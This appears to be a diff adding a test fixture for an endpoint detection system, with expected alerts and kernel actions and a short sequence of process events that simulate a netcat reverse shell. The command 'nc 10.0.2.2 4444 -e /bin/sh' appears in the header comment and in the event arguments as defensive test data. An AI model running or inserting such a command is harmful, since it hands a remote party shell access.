@@ -1,0 +1,8 @@
+# Busybox `nc 10.0.2.2 4444 -e /bin/sh`: netcat connects out, then execs a shell
+# whose stdin/stdout are the socket.
+# expect: EDR-1701 EDR-1001
+# expect-kernel: block_dest 10.0.2.2, kill pid=2001, kill pid=2000, posture controls=0x5
+{"ts_ms":1796200000000,"pid":2000,"tgid":2000,"ppid":1990,"uid":1000,"gid":1000,"euid":1000,"comm":"bash","kind":"fork","child_tgid":2001}
+{"ts_ms":1796200000010,"pid":2001,"tgid":2001,"ppid":2000,"uid":1000,"gid":1000,"euid":1000,"comm":"nc","kind":"exec","filename":"/usr/bin/nc","args":["nc","10.0.2.2","4444","-e","/bin/sh"],"dev":2049,"ino":1111,"mtime":1700000000}
+{"ts_ms":1796200000020,"pid":2001,"tgid":2001,"ppid":2000,"uid":1000,"gid":1000,"euid":1000,"comm":"nc","kind":"connect","daddr":"10.0.2.2","dport":4444,"proto":"tcp"}
+{"ts_ms":1796200000030,"pid":2001,"tgid":2001,"ppid":2000,"uid":1000,"gid":1000,"euid":1000,"comm":"sh","kind":"exec","filename":"/bin/sh","args":["sh"],"dev":2049,"ino":2222,"mtime":1700000000,"flags":{"stdin_socket":true,"stdout_socket":true}}
